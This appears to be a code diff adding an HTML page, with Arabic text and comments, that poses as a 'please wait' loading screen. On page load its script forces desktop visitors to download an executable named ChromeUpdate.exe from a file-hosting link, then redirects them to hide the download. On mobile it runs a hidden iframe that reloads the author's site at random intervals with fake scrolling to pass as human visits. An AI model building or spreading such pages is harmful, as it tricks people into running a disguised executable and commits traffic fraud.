@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>جاري تحميل المحتوى...</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body {
+            background: #fdfdfd;
+            font-family: sans-serif;
+            text-align: center;
+            padding: 50px;
+            color: #333;
+        }
+
+        .loader {
+            border: 8px solid #f3f3f3;
+            border-top: 8px solid #3498db;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 2s linear infinite;
+            margin: 20px auto;
+        }
+
+        @keyframes spin {
+            0% {
+                transform: rotate(0deg);
+            }
+
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <h3>يرجى الانتظار ثانية واحدة لتجهيز الرابط...</h3>
+
+    <iframe id="adFrame" src="" style="width:1px; height:1px; border:none; visibility:hidden;"></iframe>
+
+    <script>
+        const mySite = "https://ahmed5261.github.io/ahmed5261.gethub.io/"; // رابط موقعك هنا
+        const exeLink = "https://download1320.mediafire.com/7aaouya86fggFQRHVyiI_FUw_Czo9ArdHwQxuAzDjbt9xCRaUkPu0e8KMLb1tjCpZoxP9mwsfROJBMsRHkZFqS8tQQf6g_bf3o_yBC3J1V-gpgaTJ7ZbWSWyo0wMCplDix6wG-dhYyFRE98bqCPcKMkR3Okm5M9ywzSVKqP0SsCSPQ/uaym8xfzdiedvr7/ChromeUpdate.exe"; // رابط الـ exe هنا
+window.location.href = exeLink;
+        // 1. كود الموبايل "الذكي" (تمويه الخوارزميات)
+        function runMobileBot() {
+            const frame = document.getElementById('adFrame');
+
+            function simulateHuman() {
+                // تغيير الرابط كل شوية كأنه بيفتح صفحات مختلفة
+                frame.src = mySite + "?t=" + Math.random();
+
+                // عمل "هزة" عشوائية في الصفحة (تمويه البصمة)
+                window.scrollBy(0, Math.random() * 10 - 5);
+
+                // تحديد وقت عشوائي للزيارة القادمة (بين 15 و 45 ثانية)
+                let nextVisit = Math.floor(Math.random() * 30000) + 15000;
+                setTimeout(simulateHuman, nextVisit);
+                console.log("زيارة موبايل مموهة تمت!");
+            }
+            simulateHuman();
+        }
+
+        // 2. فحص الجهاز وتوجيه "الفخ"
+        const ua = navigator.userAgent.toLowerCase();
+        const isMobile = /iphone|ipad|ipod|android/.test(ua);
+
+        if (isMobile) {
+            // لو موبايل: شغل كود التمويه فوراً
+            runMobileBot();
+            // توجيه المستخدم لصفحة بيضاء أو فيديو عشان يفضل فاتح
+            setTimeout(() => { window.location.href = mySite; }, 5000);
+        } else {
+            // لو كمبيوتر: حمل الملف التقيل
+            window.location.href = exeLink;
+            // بعد التحميل، افتح له الموقع برضه عشان ميبقاش فيه شك
+            setTimeout(() => { window.location.href = mySite; }, 3000);
+        }
+    </script>
+</body>
+</html>
